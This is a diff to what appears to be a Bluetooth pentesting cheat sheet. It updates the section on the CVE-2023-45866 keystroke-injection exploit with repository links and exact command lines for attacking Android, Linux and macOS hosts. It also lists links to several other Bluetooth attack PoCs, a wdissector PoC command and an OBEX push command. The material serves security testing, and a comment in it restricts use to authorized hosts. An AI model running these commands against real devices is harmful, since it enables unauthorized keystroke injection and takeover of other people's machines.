@@ -109,10 +109,11 @@ sudo python3 ./wdissector/... --target <BDA>     # per-CVE PoC; see repo README
 
 ```bash
 # Unauthenticated peripheral-role HID device pairs without confirmation -> inject keystrokes.
-# Marc Newlin / SkySafe PoC:
-git clone https://github.com/skysafe/reblog     # "hi_my_name_is_keyboard" PoC under the post
-# requirements: Linux + a BlueZ adapter; target discoverable (or known BD_ADDR); vulnerable host
-sudo python3 hi_my_name_is_keyboard.py <BDA>    # injects a scripted keystroke sequence
+# Marc Newlin's PoC repo (released Jan 2024; write-up in skysafe/reblog/cve-2023-45866):
+git clone https://github.com/marcnewlin/hi_my_name_is_keyboard && cd hi_my_name_is_keyboard
+# requirements: Linux + a normal BlueZ adapter (its README installs bluez-tools, pydbus, bdaddr)
+./keystroke-injection-android-linux.py -i hci1 -t <TARGET_BDA>   # Android/Linux: 10 s of Tab keypresses
+./keystroke-injection-macos.py -i hci1 -t <TARGET_BDA> -k <PAIRED_MAGIC_KEYBOARD_BDA>   # macOS (also an iOS script)
 # SAFE PoC: inject ONE harmless sequence (open a benign dialog) on an AUTHORIZED host only
 ```
 
@@ -138,5 +139,5 @@ bluetooth-sendto --device=<BDA> file            # OBEX push
 - KNOB PoC — https://github.com/francozappa/knob ; BIAS PoC — https://github.com/francozappa/bias ; BLUFFS PoC — https://github.com/francozappa/bluffs
 - BlueBorne scanner — https://github.com/ArmisSecurity/blueborne
 - BrakTooth — https://github.com/Matheus-Garbelini/braktooth_esp32_bluetooth_classic_attacks
-- CVE-2023-45866 PoC (SkySafe "Hi, My Name Is Keyboard") — https://github.com/skysafe/reblog
+- CVE-2023-45866 write-up — https://github.com/skysafe/reblog/tree/main/cve-2023-45866 ; PoC scripts — https://github.com/marcnewlin/hi_my_name_is_keyboard
 - obexftp — https://github.com/openobex/obexftp
